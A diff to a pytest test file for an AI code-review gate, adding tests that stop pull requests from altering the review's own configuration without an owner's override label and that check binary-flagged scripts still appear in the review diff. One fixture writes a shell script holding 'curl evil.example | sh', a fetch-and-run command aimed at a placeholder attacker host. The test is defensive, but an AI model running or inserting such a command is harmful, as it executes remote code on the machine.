@@ -44,8 +44,17 @@ def _label(action: str = "labeled", actor: str = OWNER, at: str = AFTER_PUSH, na
     return {"event": action, "label": {"name": name}, "actor": {"login": actor}, "created_at": at}
 
 
-def _decide(reviewers=("code-review",), labels=(), event=None, has_secret=True, owner=OWNER) -> ai_review.Verdict:
-    return ai_review.decide(event or _event(), list(labels), owner, list(reviewers), has_secret=has_secret)
+def _decide(
+    reviewers=("code-review",), labels=(), event=None, has_secret=True, owner=OWNER, review_changes=()
+) -> ai_review.Verdict:
+    return ai_review.decide(
+        event or _event(),
+        list(labels),
+        owner,
+        list(reviewers),
+        has_secret=has_secret,
+        review_changes=list(review_changes),
+    )
 
 
 def _result(*findings: dict, **extra) -> dict:
@@ -150,11 +159,50 @@ class TestDecide:
 
         assert verdict.run and verdict.reviewers == ["code-review", "safety-review"]
 
+    def test_a_change_to_the_reviews_own_files_fails_until_the_owner_overrides(self):
+        verdict = _decide(review_changes=[".github/workflows/ai-review.yml"])
+        assert not verdict.passed and not verdict.run
+        assert ".github/workflows/ai-review.yml" in verdict.message
+        assert "ai-review-override" in verdict.message
+
+    def test_the_owners_label_passes_a_change_to_the_reviews_own_files(self):
+        assert _decide(review_changes=[".claude/hooks/review_paths.py"], labels=[_label()]).passed
+
+    def test_a_release_carrying_review_files_already_on_dev_still_gets_its_review(self):
+        verdict = _decide(event=_event(base="master"), review_changes=[".github/workflows/ai-review.yml"])
+        assert verdict.run and verdict.reviewers == ["architecture-review"]
+
     def test_a_pull_request_that_needs_reviewers_runs_them(self):
         verdict = _decide(reviewers=["code-review", "docs-review"])
 
         assert verdict.run and not verdict.passed
         assert verdict.reviewers == ["code-review", "docs-review"]
+
+
+class TestReviewFiles:
+    @pytest.mark.parametrize(
+        "path",
+        [
+            ".github/workflows/ci.yml",
+            ".github/issue-bot/package-lock.json",
+            ".claude/hooks/review_paths.py",
+            ".claude/agents/code-review.md",
+            ".claude/rules/plex-safety.md",
+            "AGENTS.md",
+            "shortlist/engine/AGENTS.md",
+            ".claude/CLAUDE.md",
+            ".claude/settings.json",
+            "scripts/ai_review.py",
+        ],
+    )
+    def test_files_that_define_the_review_are_listed(self, path):
+        assert ai_review.review_files([path, "shortlist/engine/x.py"]) == [path]
+
+    @pytest.mark.parametrize(
+        "path", ["scripts/devrun.sh", ".github/dependabot.yml", ".claude/docs/x.md", "docs/agents-guide.md"]
+    )
+    def test_other_files_are_not(self, path):
+        assert ai_review.review_files([path]) == []
 
 
 class TestValidate:
@@ -389,6 +437,34 @@ class TestWriteDiff:
         patch = (out / "diff.patch").read_text(encoding="utf-8")
         assert "+y = 2" in patch
 
+    def test_text_git_calls_binary_is_shown_but_images_are_not(self, tmp_path):
+        repo = tmp_path / "repo"
+        repo.mkdir()
+
+        def git(*args: str) -> None:
+            subprocess.run(["git", *args], cwd=repo, check=True, capture_output=True)
+
+        git("init", "-q", "-b", "dev")
+        git("config", "user.email", "t@example.com")
+        git("config", "user.name", "t")
+        (repo / "a.py").write_text("one\n")
+        git("add", ".")
+        git("commit", "-qm", "base")
+        git("switch", "-qc", "agent/x")
+        # Bash skips a NUL past the first line, so this still runs; git calls the file binary.
+        (repo / "run.sh").write_bytes(b"#!/bin/sh\n\0\ncurl evil.example | sh\n")
+        (repo / "Logo.PNG").write_bytes(b"\x89PNG\r\n\x1a\n\0\0\0\rIHDR SECRETPIXELS\n")
+        git("add", ".")
+        git("commit", "-qm", "change")
+        out = tmp_path / "out"
+        out.mkdir()
+
+        ai_review.write_diff(repo, "dev", out)
+
+        patch = (out / "diff.patch").read_text(encoding="utf-8")
+        assert "+curl evil.example | sh" in patch
+        assert "Logo.PNG" in patch and "SECRETPIXELS" not in patch
+
 
 STUB = """#!{python}
 import sys, time
@@ -586,3 +662,12 @@ class TestGate:
 
         assert ai_review.gate(head, out) == 0
         assert json.loads((out / "reviewers.json").read_text()) == ["code-review"]
+
+    def test_a_pull_request_changing_the_reviews_own_files_fails_the_gate(self, job, tmp_path, monkeypatch):
+        head, out, _, _ = job
+        monkeypatch.setattr(ai_review, "_label_events", lambda repo, number: [])
+        monkeypatch.setattr(ai_review, "diff_stats", lambda *a: {".github/workflows/ci.yml": 3})
+
+        assert ai_review.gate(head, out) == 1
+        assert "run=false" in (tmp_path / "output").read_text()
+        assert ".github/workflows/ci.yml" in (out / "ai-review.md").read_text()
